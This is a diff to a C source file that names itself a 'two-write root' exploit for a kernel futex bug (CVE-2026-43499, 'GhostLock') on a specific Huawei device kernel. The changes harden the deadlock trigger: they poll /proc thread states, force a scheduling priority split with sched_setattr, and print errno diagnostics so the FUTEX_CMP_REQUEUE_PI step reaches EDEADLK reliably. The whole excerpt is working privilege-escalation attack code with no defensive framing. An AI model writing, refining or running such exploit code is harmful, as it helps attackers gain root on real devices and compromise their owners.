@@ -1,7 +1,7 @@
 /* ghostd.c — GhostLock (CVE-2026-43499) two-write root + daemon
  * Target: Huawei BTK-W09, kernel 5.10.136-gee92b77a949c-dirty
- * Includes /proc task-state polling before FUTEX_CMP_REQUEUE_PI to ensure
- * waiter is queued in futex_wait_requeue_pi before triggering EDEADLK.
+ * Deadlock trigger hardened: poll owner & waiter /proc states, enforce
+ * priority split via sched_setattr, print exact errno on FCRQ miss.
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -72,7 +72,6 @@ static long xfutex(uint32_t *u,int op,uint32_t val,void *ts,uint32_t *u2,uint32_
 }
 static void fdset_put(fd_set *s,int w,uint64_t v){ memcpy((char*)s+w*8,&v,8); }
 
-/* Poll /proc/self/task/<tid>/stat until state is S (sleeping) or D */
 static int wait_thread_blocked(pid_t tid, int timeout_ms) {
     char path[128], buf[256];
     snprintf(path, sizeof(path), "/proc/self/task/%d/stat", tid);
@@ -411,16 +410,43 @@ int main(int argc, char **argv){
     pthread_create(&o,NULL,owner_fn,NULL);
     pthread_create(&w,NULL,waiter_fn,NULL);
     pthread_create(&h,NULL,helper_fn,NULL);
+
+    /* Wait until waiter signals it's about to block, then confirm waiter and
+       owner are actually sleeping in kernel (FUTEX_WAIT_REQUEUE_PI / LOCK_PI). */
     while(!__atomic_load_n(&w_waiting,__ATOMIC_ACQUIRE)) sched_yield();
     if (wait_thread_blocked(w_tid, 1500) < 0) {
         pr("[!] waiter did not block in time\n");
         return 1;
     }
-    setpriority(PRIO_PROCESS,w_tid,15);
+    if (o_tid > 0) wait_thread_blocked(o_tid, 500);
+
+    /* Enforce priority split: waiter nice 15 (prio 135), owner already nice 19 (139). */
+    setpriority(PRIO_PROCESS, w_tid, 15);
+
+    /* Trigger rt_mutex_adjust_prio_chain on Huawei kernel via __sched_setscheduler
+       (setpriority/set_user_nice does not invoke it on this Huawei kernel). */
+    {
+        struct {
+            uint32_t size; uint32_t sched_policy; uint64_t sched_flags;
+            int32_t sched_nice; uint32_t sched_priority;
+            uint64_t sched_runtime, sched_deadline, sched_period;
+        } attr;
+        memset(&attr, 0, sizeof(attr));
+        attr.size = sizeof(attr);
+        attr.sched_policy = SCHED_BATCH; /* 3 */
+        attr.sched_nice = 15;
+        long sr = syscall(SYS_sched_setattr, w_tid, &attr, 0);
+        pr("[M] sched_setattr(w)=%ld errno=%d\n", sr, errno);
+    }
     usleep(30000);
 
-    long ret=xfutex(&futex1,FCRQ,1,(void*)(uintptr_t)1,&futex2,0);
-    if(ret!=-1||errno!=EDEADLK){pr("[!] no EDEADLK\n");return 1;}
+    errno = 0;
+    long ret = xfutex(&futex1, FCRQ, 1, (void*)(uintptr_t)1, &futex2, 0);
+    pr("[M] FCRQ ret=%ld errno=%d (%s)\n", ret, errno, strerror(errno));
+    if(ret!=-1 || errno!=EDEADLK){
+        pr("[!] no EDEADLK\n");
+        return 1;
+    }
     pr("[+] EDEADLK\n");
     __atomic_store_n(&edeadlk_done,1,__ATOMIC_RELEASE);
 
